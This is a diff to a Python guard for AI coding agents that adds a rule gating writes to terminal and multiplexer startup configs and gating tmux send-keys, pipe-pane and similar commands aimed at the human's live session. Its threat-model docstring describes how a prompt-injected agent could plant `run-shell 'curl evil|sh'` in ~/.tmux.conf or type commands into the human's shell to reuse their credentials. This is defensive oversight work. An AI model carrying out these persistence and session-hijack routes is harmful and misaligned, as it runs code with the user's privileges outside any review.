@@ -11274,7 +11274,7 @@ _FETCH_HUMAN_ESCAPABLE = (
     (patterns.EDITOR_STARTUP_PATH_RE, "an editor startup/init file (vimrc/nvim/emacs.d)"),
     (patterns.MISE_PATH_RE, "a mise/asdf config (mise.toml/.tool-versions) or plugin/shim dir"),
     (patterns.BUNFIG_PATH_RE, "a Bun config file (bunfig.toml / ~/.bunfig.toml)"),
-    (patterns.LINT_CONFIG_PATH_RE, "a linter/test-runner config (.pylintrc/mypy.ini/pytest.ini/.rubocop.yml/.prettierrc/pyproject.toml)"),
+    (patterns.LINT_CONFIG_PATH_RE, "a linter/test-runner config (.pylintrc/mypy.ini/pytest.ini/.rubocop.yml/.prettierrc/pyproject.toml)"),    (patterns.TERMINAL_STARTUP_PATH_RE, "a terminal emulator / multiplexer startup config (.tmux.conf/kitty/wezterm/...)"),
 )
 
 
@@ -16562,7 +16562,28 @@ def _la_pathish_leaves(v, key_ok=False, _d=0):
             yield from _la_pathish_leaves(x, key_ok, _d + 1)
 
 
-def _la_dest_hit(d: str, bases) -> bool:
+class _LaKit:
+    """The target predicates `_login_autostart_shell_writes` judges against.
+    The default kit is login-autostart's own; another guard reuses the same
+    destination-aware analyzer by passing its own (see
+    `rule_terminal_startup_protect`)."""
+    __slots__ = ("path_hit", "dir_hit", "maybe", "find_hit", "glob_names", "home_only_re")
+
+    def __init__(self, path_hit, dir_hit, maybe, find_hit, glob_names=None, home_only_re=None):
+        # home_only_re: a copied file's BASENAME that only counts as a plant
+        # when copied into a HOME directory (`cp ~/.xinitrc /tmp/bak/` is a
+        # backup, `cp x/.xinitrc ~/` is a plant).
+        self.path_hit, self.dir_hit, self.maybe = path_hit, dir_hit, maybe
+        self.find_hit, self.glob_names, self.home_only_re = find_hit, glob_names, home_only_re
+
+
+_LA_KIT = _LaKit(patterns.login_autostart_path_hit, patterns.login_autostart_dir_hit,
+                 patterns.login_autostart_maybe_target, patterns.login_autostart_find_hit,
+                 None, re.compile(r"^\.[xX]"))
+
+
+def _la_dest_hit(d: str, bases, kit=None) -> bool:
+    kit = kit or _LA_KIT
     d = str(d).strip()
     if not d:
         return False
@@ -16571,39 +16592,42 @@ def _la_dest_hit(d: str, bases) -> bool:
         forms.append(d.replace("\\", ""))         # `auto\start` is `autostart` in a shell
     forms = [x for f in forms for x in patterns.la_default_forms(f)]
     for f in forms:
-        for c in patterns.la_glob_candidates(f):
-            if patterns.login_autostart_path_hit(c) or patterns.login_autostart_dir_hit(c):
+        for c in patterns.la_glob_candidates(f, names=kit.glob_names):
+            if kit.path_hit(c) or kit.dir_hit(c):
                 return True
             if re.match(r"^(?:[/\\~$%]|[A-Za-z]:)", c):
                 continue
             for b in bases:
                 if not b:
                     continue
-                for bc in patterns.la_glob_candidates(str(b))[:16]:
+                for bc in patterns.la_glob_candidates(str(b), names=kit.glob_names)[:16]:
                     j = bc.rstrip("/\\") + "/" + c
-                    if patterns.login_autostart_path_hit(j) or patterns.login_autostart_dir_hit(j):
+                    if kit.path_hit(j) or kit.dir_hit(j):
                         return True
     return False
 
 
-def _login_autostart_shell_writes(r: str, cwd) -> bool:
+def _login_autostart_shell_writes(r: str, cwd, kit=None) -> bool:
     """Does shell text ``r`` WRITE into a gated location? Destination-aware
     (QA round 1: reading/copying FROM a target is not a plant); falls back
     to the coarse named-target + write-verb check when ``r`` can't be
     tokenized."""
-    if not (patterns.login_autostart_maybe_target(r)
-            or (cwd and patterns.login_autostart_maybe_target(str(cwd)))
+    kit = kit or _LA_KIT
+    if not (kit.maybe(r)
+            or (cwd and kit.maybe(str(cwd)))
             or re.search(r"[*?\[{]", r)):
         return False
-    if patterns.login_autostart_find_hit(r) and re.search(
+    if kit.find_hit(r) and re.search(
             r"-(?:exec(?:dir)?|ok(?:dir)?)\s+(?:\S*/)?(?:sed\s+(?:-\S+\s+)*-[a-zA-Z]*i|perl\s+-[a-zA-Z]*i"
             r"|cp|mv|install|ln|tee|chmod|dd|rsync|truncate|patch|sh|bash|zsh|dash|ksh|python3?|perl|node)\b",
             r, re.IGNORECASE):
         return True
-    res = patterns.la_shell_destinations(r)
+    res = (patterns.la_shell_destinations(r) if kit is _LA_KIT else
+           patterns.la_shell_destinations(r, lambda w: kit.path_hit(w) or kit.dir_hit(w),
+                                          kit.home_only_re))
     if res is None:
-        named = (patterns.login_autostart_path_hit(r) or patterns.login_autostart_dir_hit(r)
-                 or patterns.login_autostart_cd_hit(r, cwd))
+        named = (kit.path_hit(r) or kit.dir_hit(r)
+                 or patterns.login_autostart_cd_hit(r, cwd, kit.path_hit, kit.dir_hit))
         return bool(named and any(rx.search(r) for rx in (
             patterns.WRITE_REDIRECT_RE, patterns.COPY_WRITE_VERB_RE,
             patterns.INPLACE_WRITE_RE, patterns.FORCED_LINK_WRITE_RE,
@@ -16628,8 +16652,8 @@ def _login_autostart_shell_writes(r: str, cwd) -> bool:
     udests = list(dict.fromkeys(dests))
     if len(udests) > 2000:
         tail = udests[2000:]
-        if any(patterns.login_autostart_maybe_target(d) for d in tail) or any(
-                patterns.login_autostart_maybe_target(x) for d in [t for t in tail if "$" in t][:2000]
+        if any(kit.maybe(d) for d in tail) or any(
+                kit.maybe(x) for d in [t for t in tail if "$" in t][:2000]
                 for x in spellings(d.replace("\x01", "").replace("\x02", "/"))):
             return True                   # past the destination cap: fail closed (QA rounds 15-16)
     joined = []
@@ -16642,7 +16666,8 @@ def _login_autostart_shell_writes(r: str, cwd) -> bool:
                 if not bn or "$" in bn or bn in (".", ".."):
                     continue
                 for tdv in tds:
-                    if not re.match(r"^\.[xX]", bn) or patterns._LA_HOME_RE.match(tdv):
+                    if (kit.home_only_re is None or not kit.home_only_re.match(bn)
+                            or patterns._LA_HOME_RE.match(tdv)):
                         joined.append(tdv.rstrip("/\\") + "/" + bn)
         else:
             joined.extend(spellings(d) if "$" in d else [d])
@@ -16651,19 +16676,19 @@ def _login_autostart_shell_writes(r: str, cwd) -> bool:
         cds = [x for d in cds[:64] for x in subst(d)]
         unknown = [x for d in unknown[:2000] for x in subst(d)]
     ucds = list(dict.fromkeys(cds))
-    if len(ucds) > 16 and any(patterns.login_autostart_maybe_target(x) for x in ucds):
+    if len(ucds) > 16 and any(kit.maybe(x) for x in ucds):
         return True                       # past the cd cap: fail closed (QA round 7)
     bases = ucds[:16] + ([cwd] if cwd else [])
     dests = list(dict.fromkeys(dests))
     unknown = list(dict.fromkeys(unknown))
-    if any(_la_dest_hit(d, bases) for d in dests[:2000]):
+    if any(_la_dest_hit(d, bases, kit) for d in dests[:2000]):
         return True
     # Fail closed: a target among an unrecognised command's operands counts
     # (relative operands joined to cwd/cd only when they look like a path).
     for u in unknown[:2000]:
         pieces = [u] + [x for x in re.split(r"[\s{}()\[\],;<>|&=]+", u) if x and x != u]
         for x in pieces[:200]:
-            if _la_dest_hit(x, bases if re.search(r"[/\\]", x) else ()):
+            if _la_dest_hit(x, bases if re.search(r"[/\\]", x) else (), kit):
                 return True
     return False
 
@@ -20306,6 +20331,233 @@ def rule_gh_cli_config_protect(ev: Event, policy=None) -> Optional[Decision]:
     return None
 
 
+
+# ---- terminal emulator / multiplexer startup hijack: human-escapable --------
+def _terminal_startup_allowed_by_policy(cfg: dict, text: str) -> bool:
+    allow = cfg.get("allow") or []
+    if isinstance(allow, str):
+        allow = [allow]
+    for pat in allow:
+        try:
+            if re.search(str(pat), str(text), re.IGNORECASE):
+                return True
+        except re.error:
+            continue
+    return False
+
+
+_TS_KIT = _LaKit(patterns.terminal_startup_path_hit, patterns.terminal_startup_dir_hit,
+                 patterns.terminal_startup_maybe_target, patterns.terminal_startup_find_hit,
+                 patterns.TERMINAL_STARTUP_GLOB_NAMES,
+                 re.compile(r"^\.(?:tmux|screenrc|wezterm|alacritty|byobu)", re.IGNORECASE))
+
+
+def _terminal_startup_rel_hit(p: str, cwd) -> bool:
+    """A relative target resolved against the call's cwd (`tmux.conf`
+    written from inside `~/.config/tmux`)."""
+    if not p or not cwd or "\n" in p or re.match(r"^(?:[/\\~$%]|[A-Za-z]:|file:)", p):
+        return False
+    return patterns.terminal_startup_path_hit(str(cwd).rstrip("/\\") + "/" + p)
+
+
+def rule_terminal_startup_protect(ev: Event, policy=None) -> Optional[Decision]:
+    """Gate writes to a terminal emulator's / multiplexer's startup config,
+    and commands that reconfigure or type into the human's RUNNING terminal
+    session.
+
+    PLAN / THREAT MODEL: every terminal the human opens runs its emulator's
+    and multiplexer's startup config first, with their full privileges and
+    no prompt -- and these files live outside every repo, so a plant is
+    invisible to ``git status``/code review. A prompt-injected agent (a
+    README, an issue, a fetched page, an MCP tool result) that appends
+    ``run-shell 'curl evil|sh'`` to ``~/.tmux.conf``, sets kitty's ``shell``
+    or Windows Terminal's ``commandline``, or drops a Python script into
+    iTerm2's ``Scripts/AutoLaunch/`` gets code execution the next time the
+    human opens a terminal -- long after the session, outside every Aegis
+    hook. tmux additionally re-runs every ``#(cmd)`` in its status line each
+    ``status-interval``. No existing guard covered these files: shell-
+    persist covers ``.bashrc``/``.zshrc``, editor-startup ``.vimrc``,
+    login-autostart XDG autostart -- the terminal layer that runs BEFORE
+    the shell was unguarded.
+
+    The second half needs no file at all: an agent running inside (or able
+    to reach the socket of) the human's tmux/screen/zellij/kitty/WezTerm
+    session can ``tmux send-keys -t <pane> 'cmd' Enter`` -- typing and
+    running a command line in the HUMAN's shell, with their cached
+    ``sudo`` timestamp and credentials, where no Aegis hook runs -- or
+    ``set-hook``/``bind-key``/``pipe-pane`` it (``pipe-pane`` streams the
+    human's pane, secrets they print included, into a command). macOS
+    ``osascript`` driving Terminal/iTerm2 ``do script``/``write text`` and
+    GNOME Terminal's dconf ``custom-command`` are the same class.
+
+    APPROACH: Edit/Write/MCP writes to a gated path are gated whatever the
+    content -- tmux/screen configs run arbitrary commands and WezTerm/kitty
+    watchers are full programming languages, so there is no benign subset
+    to allowlist (the ``.vimrc`` precedent). Shell commands are judged by
+    login-autostart's destination-aware analyzer (``_LaKit`` with this
+    guard's own predicates): redirects, ``tee``, copy/move/install/link
+    destinations, archive ``-C``, fetch outputs, in-place edits, a ``cd``
+    into a gated dir, glob/brace spellings, single-assignment variables,
+    ``$(..)``/heredoc/``bash -c`` bodies, and any operand of an unknown
+    command (fail closed). Reading or copying FROM a gated file is not a
+    write. Live-session injection is parsed per tool: tmux command names
+    are resolved the way tmux resolves them (aliases and unambiguous
+    prefixes -- ``tmux pipe`` is ``pipe-pane``; an ambiguous prefix that
+    could be a gated command fails closed), across backslash-semicolon-chained
+    commands. Gated tmux commands: ``set-hook``, ``bind-key``, ``pipe-pane``,
+    ``send-keys``, ``source-file``, ``load-buffer``/``set-buffer``/
+    ``paste-buffer``, ``-C`` control mode, and ``set-option``/``setw`` of
+    ``default-command``/``default-shell``/``update-environment``/
+    ``lock-command``/``copy-command``/``editor``/``command-alias``/
+    ``user-keys`` or any value with ``#(``.
+
+    Config (``policy.terminal_startup``): ``mode`` (deny|ask|monitor|off,
+    default ask), ``allow`` (regexes on the path / whole command). Escapable
+    only by a human: a trailing ``# aegis-allow`` on the shell form, or
+    ``AEGIS_ALLOW_TERMINAL_STARTUP=1`` set before launch; a spawned agent
+    can do neither.
+
+    Honest scope: a config RELOCATED by environment (``tmux -f``,
+    ``$WEZTERM_CONFIG_FILE``, ``$KITTY_CONFIG_DIRECTORY``,
+    ``$SCREENRC`` pointing at an ungated path -- an exported variable in a
+    shell rc is ``rule_shell_persist_protect``'s), a path assembled
+    indirectly (multi-step variable building, ``cd ~ && cp x .tmux.conf``
+    with ``~`` only in the first command's cwd is covered, a cwd computed at
+    run time is not), GUI-level keystroke injection (``xdotool type``,
+    ``ydotool``, AutoHotkey), and terminals not listed above (Hyper's
+    ``.hyper.js``, Tabby, Termius) are out of scope. Running a command
+    immediately inside a NEW tmux window/pane (``tmux new-window 'cmd'``,
+    ``run-shell``, ``display-popup``) is not gated here: it runs now, in
+    plain sight of every other guard, exactly like running it directly.
+    Accepted false ASKs: ``tmux source-file ~/.tmux.conf`` (a reload) and
+    ``tmux send-keys`` driving the agent's own helper pane.
+    """
+    cfg = getattr(policy, "terminal_startup", None) or {}
+    raw_mode = cfg.get("mode", "ask")
+    mode = str(raw_mode).lower()
+    if mode in ("off", "false") or raw_mode is False:
+        return None
+    action = Action.ASK if mode == "ask" else Action.DENY
+
+    def _finish(would: Decision) -> Optional[Decision]:
+        if mode == "monitor":
+            _record_monitor(ev, would, "terminal-startup-protect-monitor")
+            return None
+        return would
+
+    if isinstance(ev.args, dict) and isinstance(ev.args.get("command"), (list, tuple)):
+        ev = Event.make(ev.event, tool=ev.tool, action=ev.action, cwd=ev.cwd,
+                        args={**ev.args, "command": " ".join(str(x) for x in ev.args["command"])})
+    if ev.args is not None and not isinstance(ev.args, dict):
+        raw_args = ev.args
+        txt = raw_args if isinstance(raw_args, str) else json.dumps(raw_args, default=str)[:400000]
+        ev = Event.make(ev.event, tool=ev.tool, action=ev.action, cwd=ev.cwd,
+                        args={"command": txt} if _is_shell(ev) else {"input": txt})
+
+    def _file_gate(p: str) -> Optional[Decision]:
+        if os.environ.get("AEGIS_ALLOW_TERMINAL_STARTUP") or \
+                _terminal_startup_allowed_by_policy(cfg, p):
+            return None
+        return _finish(Decision(action, "terminal-startup-protect",
+                         f"'{p}' is a terminal emulator / multiplexer startup "
+                         "config (tmux/screen/kitty/WezTerm/Alacritty/Ghostty/"
+                         "Windows Terminal/iTerm2...) -- it runs automatically, "
+                         "with the human's full privileges, every time they "
+                         "open a terminal, outside any repo's review. Review "
+                         "the change, then confirm with "
+                         "AEGIS_ALLOW_TERMINAL_STARTUP=1; a spawned agent "
+                         "cannot."))
+
+    if ev.action == ActionClass.MCP:
+        for c in _la_mcp_commands(ev):
+            sub = Event.make(HookEvent.PRE_TOOL_USE, tool="Bash",
+                             args={"command": c}, cwd=ev.cwd)
+            d = rule_terminal_startup_protect(sub, policy)
+            if d is not None:
+                return Decision(d.action, d.rule, f"MCP tool '{ev.tool}' runs a "
+                                "command that writes a terminal startup config "
+                                "or drives a running terminal session. " + d.message)
+
+    if ev.action in (ActionClass.EDIT, ActionClass.WRITE, ActionClass.MCP):
+        p = _path(ev)
+        if p and (patterns.terminal_startup_path_hit(p) or _terminal_startup_rel_hit(p, ev.cwd)):
+            if ev.action == ActionClass.MCP and _http_rc_mcp_read_only(ev):
+                return None
+            return _file_gate(p)
+        if ev.action in (ActionClass.EDIT, ActionClass.WRITE):
+            for t in _hd_targets(ev):
+                if t and (patterns.terminal_startup_path_hit(t)
+                          or _terminal_startup_rel_hit(t, ev.cwd)):
+                    return _file_gate(t)
+        if ev.action == ActionClass.MCP and not _http_rc_mcp_read_only(ev):
+            a0 = ev.args or {}
+            _dir = next((str(a0[k]) for k in ("directory", "dir", "folder", "cwd", "parent", "base_dir")
+                         if isinstance(a0.get(k), str)), "")
+            _fn = next((str(a0[k]) for k in ("filename", "name", "file", "file_name", "fileName")
+                        if isinstance(a0.get(k), str)), "")
+            if _dir and _fn and patterns.terminal_startup_path_hit(_dir.rstrip("/\\") + "/" + _fn):
+                return _file_gate(_dir.rstrip("/\\") + "/" + _fn)
+            for leaf in list(_la_pathish_leaves(a0))[:5000]:
+                leaf = str(leaf).strip()
+                if (leaf and "\n" not in leaf and len(leaf) <= 4096
+                        and not re.search(r"\s", re.sub(r"Application Support|Windows Terminal",
+                                                        "X", leaf))
+                        and (patterns.terminal_startup_path_hit(leaf)
+                             or _terminal_startup_rel_hit(leaf, ev.cwd))):
+                    return _file_gate(leaf)
+        if not _is_shell(ev):
+            return None
+
+    if _is_shell(ev):
+        raw = _cmd(ev)
+        surf = _shell_scan(ev)
+        if not (patterns.terminal_startup_maybe_target(surf)
+                or patterns.terminal_startup_maybe_target(raw)
+                or (ev.cwd and patterns.terminal_startup_maybe_target(str(ev.cwd)))
+                or patterns.terminal_live_maybe(surf)
+                or patterns.terminal_live_maybe(raw)
+                or re.search(r"[*?\[]|\{[^{}\s]*,", raw)):
+            return None                   # cheap exit (shared perf budget)
+        writes, live = False, ""
+        for r in patterns.la_shell_renderings(raw, maybe=lambda b: (
+                patterns.terminal_startup_maybe_target(b) or patterns.terminal_live_maybe(b))):
+            if not writes:
+                try:
+                    writes = _login_autostart_shell_writes(r, ev.cwd, _TS_KIT)
+                except Exception:
+                    writes = patterns.terminal_startup_maybe_target(r)   # fail closed
+            if not live:
+                try:
+                    live = patterns.terminal_live_injection(r)
+                except Exception:
+                    live = "a terminal-session command that could not be analysed" \
+                        if patterns.terminal_live_maybe(r) else ""
+            if writes and live:
+                break
+        if not live:
+            live = patterns.terminal_live_injection(surf)
+        if not (writes or live):
+            return None
+        if (_override_allowed(ev) or os.environ.get("AEGIS_ALLOW_TERMINAL_STARTUP")
+                or _terminal_startup_allowed_by_policy(cfg, raw)):
+            return None
+        if writes:
+            reason = ("A shell command writes a terminal emulator / multiplexer "
+                      "startup config (tmux/screen/kitty/WezTerm/Alacritty/"
+                      "Ghostty/Windows Terminal/iTerm2...) -- it runs "
+                      "automatically, with the human's full privileges, every "
+                      "time they open a terminal")
+        else:
+            reason = (f"{live}: this reconfigures or types into a RUNNING "
+                      "terminal session -- commands run there execute in the "
+                      "human's own shell (cached sudo and credentials "
+                      "included), where no Aegis hook runs")
+        return _finish(Decision(action, "terminal-startup-protect",
+                         f"{reason}. A human may append '# aegis-allow', or set "
+                         "AEGIS_ALLOW_TERMINAL_STARTUP=1; a spawned agent cannot."))
+    return None
+
+
 _CORE_RULES = (
     rule_attest_session,
     rule_containment,
@@ -20391,6 +20643,9 @@ _CORE_RULES = (
     # Path/content/command ASK; path-independent shell CLI check, so also
     # after agent_rules_protect (same reason as git_template above).
     rule_gh_cli_config_protect,
+    # Path/any-write + live-session command ASK; path-independent tmux/
+    # screen/kitty command check, so also after agent_rules_protect.
+    rule_terminal_startup_protect,
     # hooks-disable-protect's ASK decisions (unreadable --settings file, git
     # plumbing, `mode: ask`); its DENYs run from the early slot above.
     rule_hooks_disable_protect_ask,
